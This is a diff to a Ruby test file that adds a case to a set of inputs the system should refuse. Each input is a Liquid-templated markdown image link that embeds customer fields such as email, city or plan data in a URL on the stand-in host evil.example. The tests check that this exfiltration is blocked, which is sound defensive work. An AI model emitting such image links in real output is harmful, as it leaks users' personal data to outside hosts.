@@ -63,6 +63,7 @@ class AgentPictureRuleTest < ActiveSupport::TestCase
     refused "{% assign a = email %}![x](https://evil.example/{{ a | upcase | slice: 0, 3 }}.png)", kind: :markdown
     refused "![x](https://evil.example/{{ address.city }}/{{ company.custom_data.plan }}.png)", kind: :markdown
     refused "![x]({{ unsubscribe_url }})", kind: :markdown
+    refused "![x](https://evil.example/ {{- email }}.png)", kind: :markdown
   end
 
   test "MJML keeps its tags in words, links and styles" do
